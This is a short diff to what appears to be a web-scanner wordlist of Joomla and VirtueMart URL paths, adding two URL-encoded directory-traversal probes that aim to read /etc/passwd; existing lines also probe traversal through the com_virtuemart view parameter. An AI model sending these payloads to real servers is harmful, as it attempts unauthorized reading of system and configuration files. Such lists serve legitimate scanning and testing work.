@@ -86,3 +86,5 @@
 /modules/mod_virtuemart_cart/mod_virtuemart_cart.xml
 /index.php?option=com_virtuemart&view=../../../nonexistent&tmpl=component
 /index.php?option=com_virtuemart&view=../../../configuration&tmpl=component
+/uploads/..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+/uploads/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
